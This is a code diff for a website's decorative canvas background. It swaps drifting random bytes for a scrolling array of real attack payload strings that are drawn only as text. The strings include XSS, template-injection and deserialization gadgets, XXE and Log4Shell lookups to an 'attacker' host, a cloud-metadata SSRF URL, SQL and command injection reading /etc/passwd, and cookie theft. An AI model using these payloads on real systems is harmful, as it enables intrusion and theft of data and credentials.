@@ -149,18 +149,39 @@
 
   // gentle scan background (default on research pages): rows of bytes drifting up very slowly,
   // and a darker middle so the text stays easy to read
+  const PAYLOADS = [
+    "jaVasCript:/*-/*`/*\\`/*'/*\"/**/(/* */oNcliCk=alert() )//%0D%0A%0d%0a//</stYle/</titLe/</teXtarEa/</scRipt/--!>\\x3csVg/<sVg/oNloAd=alert()//>\\x3e",
+    "{{''.__class__.__mro__[1].__subclasses__()[407]('id',shell=True,stdout=-1).communicate()}}",
+    "{\"$type\":\"System.Windows.Data.ObjectDataProvider, PresentationFramework\",\"MethodName\":\"Start\",\"MethodParameters\":{\"$type\":\"System.Collections.ArrayList\",\"$values\":[\"cmd\",\"/c calc\"]}}",
+    "<?xml version=\"1.0\"?><!DOCTYPE r [<!ENTITY % x SYSTEM \"http://attacker/evil.dtd\"> %x;]><r>&exfil;</r>",
+    "' UNION SELECT NULL,table_name,NULL FROM information_schema.tables-- -",
+    "${jndi:ldap://${sys:java.version}.attacker/a}",
+    "rO0ABXNyABdqYXZhLnV0aWwuUHJpb3JpdHlRdWV1ZZTaMLT7P4KxAwACSQAEc2l6ZUwACmNvbXBhcmF0b3J0",
+    "AAEAAAD/////AQAAAAAAAAAMAgAAAF5NaWNyb3NvZnQuUG93ZXJTaGVsbC5FZGl0b3I=",
+    "{\"__proto__\":{\"shell\":\"node\",\"NODE_OPTIONS\":\"--require /proc/self/environ\"}}",
+    "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+    "gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A",
+    "'||(SELECT CASE WHEN (1=1) THEN pg_sleep(5) ELSE pg_sleep(0) END)--",
+    "../../../../../../proc/self/environ%00.png",
+    "\"><svg/onload=eval(atob`YWxlcnQoZG9jdW1lbnQuZG9tYWluKQ==`)>",
+    "O:8:\"Monolog\\Handler\\SyslogUdpHandler\":1:{s:9:\"\\0*\\0socket\";O:29:\"Monolog\\Handler\\BufferHandler\"",
+    "%0d%0aContent-Length:%200%0d%0a%0d%0aHTTP/1.1%20200%20OK%0d%0a",
+    "{{#with \"s\" as |string|}}{{#with \"e\"}}{{#with split as |conslist|}}{{this.pop}}",
+    "<!--#exec cmd=\"/bin/bash -c 'id'\"-->",
+    ";${IFS}cat${IFS}/etc/passwd${IFS}#",
+    "<iframe srcdoc=\"<script>parent.postMessage(document.cookie,'*')</script>\">"
+  ];
   function startScan() {
-    const c = document.getElementById('bin');
-    if (!c || c.dataset.on) return; c.dataset.on = 'scan';
-    const ctx = c.getContext('2d'), LH = 20, COLW = 80;
+    const c = document.getElementById('bin'); if (!c || c.dataset.on) return; c.dataset.on = 'scan';
+    const ctx = c.getContext('2d'), LH = 18;
+    const pick = () => PAYLOADS[(Math.random() * PAYLOADS.length) | 0];
+    const row = () => ({ s: pick() + '    ' + pick() + '    ' + pick(), x: -Math.random() * 500, red: Math.random() < 0.12 });
     let rows = [], off = 0, W = 0, H = 0;
-    const byteRow = () => Array.from({ length: Math.ceil(W / COLW) + 1 }, () => Array.from({ length: 8 }, rnd01).join(''));
     function draw() {
-      ctx.clearRect(0, 0, W, H); ctx.font = '12px monospace';
+      ctx.clearRect(0, 0, W, H); ctx.font = '11px monospace';
       rows.forEach((r, j) => {
-        const y = j * LH - off;
-        ctx.fillStyle = 'rgba(200,200,200,0.2)';
-        r.forEach((s, i) => ctx.fillText(s, 10 + i * COLW, y));
+        ctx.fillStyle = r.red ? 'rgba(255,60,60,0.28)' : 'rgba(200,200,200,0.2)';
+        ctx.fillText(r.s, r.x, j * LH - off);
       });
       const m = ctx.createRadialGradient(W / 2, H / 2, Math.min(W, H) * 0.15, W / 2, H / 2, Math.max(W, H) * 0.6);
       m.addColorStop(0, 'rgba(10,10,10,0.5)'); m.addColorStop(1, 'rgba(10,10,10,0)');
@@ -169,13 +190,14 @@
     function size() {
       const dpr = Math.min(devicePixelRatio || 1, 2); W = innerWidth; H = innerHeight;
       c.width = W * dpr; c.height = H * dpr; ctx.setTransform(dpr, 0, 0, dpr, 0, 0);
-      rows = Array.from({ length: Math.ceil(H / LH) + 2 }, byteRow); draw();
+      rows = Array.from({ length: Math.ceil(H / LH) + 2 }, row); draw();
     }
     let last = 0;
     function loop(now) {
-      if (now - last > 33 && !document.hidden) {               // about 30 frames a second is plenty for slow motion
+      if (now - last > 33 && !document.hidden) {
         const k = last ? Math.min(3, (now - last) / 33) : 1; last = now;
-        off += 0.6 * k; if (off >= LH) { off -= LH; rows.shift(); rows.push(byteRow()); }
+        off += 0.6 * k;
+        if (off >= LH) { off -= LH; rows.shift(); rows.push(row()); }
         draw();
       }
       requestAnimationFrame(loop);
